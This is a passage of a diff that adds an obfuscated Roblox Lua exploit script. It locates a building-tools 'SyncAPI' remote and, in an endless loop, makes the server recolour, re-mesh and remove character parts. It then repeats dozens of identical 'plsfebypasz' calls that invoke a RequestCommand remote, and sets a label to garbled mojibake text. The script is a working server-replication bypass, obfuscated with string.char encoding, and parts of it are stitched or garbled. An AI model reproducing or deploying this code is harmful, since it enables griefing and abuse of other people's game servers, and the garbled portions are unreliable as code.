+local _a=game.Players.LocalPlayer local _b=_a.Character local _c for _d,_e in ipairs(_a:GetDescendants())do if _e.Name==string.char(83,121,110,99,65,80,73)then _c=_e.Parent break end end if not _c then for _d,_e in ipairs(game.ReplicatedStorage:GetDescendants())do if _e.Name==string.char(83,121,110,99,65,80,73)then _c=_e.Parent break end end end if not _c then warn(string.char(117,114,32,110,111,116,32,104,97,118,101,32,102,51,120))return end local _f=_c.SyncAPI.ServerEndpoint function _d(_g)spawn(function()_f:InvokeServer(unpack(_g))end)end function SetMesh(_h,_i)local _j={[1]=string.char(67,114,101,97,116,101,77,101,115,104,101,115),[2]={[1]={[string.char(80,97,114,116)]=_h}}}local _k={[1]=string.char(83,121,110,99,77,101,115,104),[2]={[1]={[string.char(80,97,114,116)]=_h,[string.char(77,101,115,104,84,121,112,101)]=_i}}}_d(_j)_d(_k)end function SetColor(_h,_l)local _m={string.char(83,121,110,99,67,111,108,111,114),{{Part=_h,Color=_l,UnionColoring=true}}}_d(_m)end function Remove(_h)local _n={[1]=string.char(82,101,109,111,118,101),[2]={[1]=_h}}_d(_n)end local _o={Enum.MeshType.Brick,Enum.MeshType.Cylinder,Enum.MeshType.Sphere,Enum.MeshType.Wedge,Enum.MeshType.Head}local _p={string.char(66,114,105,103,104,116,32,114,101,100),string.char(66,114,105,103,104,116,32,121,101,108,108,111,119),string.char(66,114,105,103,104,116,32,111,114,97,110,103,101),string.char(66,114,105,103,104,116,32,118,105,111,108,101,116),string.char(66,114,105,103,104,116,32,98,108,117,101),string.char(66,114,105,103,104,116,32,98,108,117,105,115,104,32,103,114,101,101,110),string.char(66,114,105,103,104,116,32,103,114,101,101,110)}function RemoveMesh(_h)for _d,_q in pairs(_h:GetChildren())do if _q:IsA(string.char(83,112,101,99,105,97,108,77,101,115,104))or _q:IsA(string.char(66,108,111,99,107,77,101,115,104))or _q:IsA(string.char(67,121,108,105,110,100,101,114,77,101,115,104))then Remove(_q)end end end function Meshes(_h)RemoveMesh(_h)SetMesh(_h,_o[math.random(1,#_o)])end while true do wait(0.9)_b=_a.Character if not _b then continue end for _d,_e in ipairs(_b:GetDescendants())do if _e:IsA(string.char(66,97,115,101,80,97,114,116))then SetColor(_e,BrickColor.new(_p[math.random(1,#_p)]).Color)Meshes(_e)end end end
+end)
+plsfebypasz("vvvvv", function()
+	RequestCommand:InvokeServer("/")
+end)
+plsfebypasz("vvvvv", function()
+	RequestCommand:InvokeServer("/")
+end)
+plsfebypasz("vvvvv", function()
+	RequestCommand:InvokeServer("/")
+end)
+plsfebypasz("vvvvv", function()
+	RequestCommand:InvokeServer("/")
+end)
+plsfebypasz("vvvvv", function()
+	RequestCommand:InvokeServer("/")
+end)
+plsfebypasz("vvvvv", function()
+	RequestCommand:InvokeServer("/")
+end)
+plsfebypasz("vvvvv", function()
+	RequestCommand:InvokeServer("/")
+end)
+plsfebypasz("vvvvv", function()
+	RequestCommand:InvokeServer("/")
+end)
+plsfebypasz("vvvvv", function()
+	RequestCommand:InvokeServer("/")
+end)
+plsfebypasz("vvvvv", function()
+	RequestCommand:InvokeServer("/")
+end)
+plsfebypasz("vvvvv", function()
+	RequestCommand:InvokeServer("/")
+end)
+plsfebypasz("vvvvv", function()
+	RequestCommand:InvokeServer("/")
+end)
+plsfebypasz("vvvvv", function()
+	RequestCommand:InvokeServer("/")
+end)
+plsfebypasz("vvvvv", function()
+	RequestCommand:InvokeServer("/")
+end)
+plsfebypasz("vvvvv", function()
+	RequestCommand:InvokeServer("/")
+end)
+plsfebypasz("vvvvv", function()
+	RequestCommand:InvokeServer("/")
+end)
+plsfebypasz("vvvvv", function()
+	RequestCommand:InvokeServer("/")
+end)
+plsfebypasz("vvvvv", function()
+	RequestCommand:InvokeServer("/")
+end)
+plsfebypasz("vvvvv", function()
+	RequestCommand:InvokeServer("/")
+end)
+plsfebypasz("vvvvv", function()
+	RequestCommand:InvokeServer("/")
+end)
+plsfebypasz("vvvvv", function()
+	RequestCommand:InvokeServer("/")
+end)
+plsfebypasz("vvvvv", function()
+	RequestCommand:InvokeServer("/")
+end)
+plsfebypasz("vvvvv", function()
+	RequestCommand:InvokeServer("/")
+end)
+plsfebypasz("vvvvv", function()
+	RequestCommand:InvokeServer("/")
+end)
+plsfebypasz("vvvvv", function()
+	RequestCommand:InvokeServer("/")
+end)
+plsfebypasz("vvvvv", function()
+	RequestCommand:InvokeServer("/")
+end)
+plsfebypasz("vvvvv", function()
+	RequestCommand:InvokeServer("/")
+end)
+plsfebypasz("vvvvv", function()
+	RequestCommand:InvokeServer("/")
+end)
+plsfebypasz("vvvvv", function()
+	RequestCommand:InvokeServer("/")
+end)
+plsfebypasz("vvvvv", function()
+	RequestCommand:InvokeServer("/")
+end)
+plsfebypasz("vvvvv", function()
+	RequestCommand:InvokeServer("/")
+end)
+plsfebypasz("vvvvv", function()
+	RequestCommand:InvokeServer("/")
+end)
+plsfebypasz("vvvvv", function()
+	RequestCommand:InvokeServer("/")
+end)
+
+wait(2)
+Brog.Text = [[ �Z��L���i���Z��L���i���Z��L���i���Z��L���i���Z��L���i��]]
+
+-- end of all script 
+end;
+task.spawn(C_11);
+
+return LMG2L["ScreenGui_1"], require;
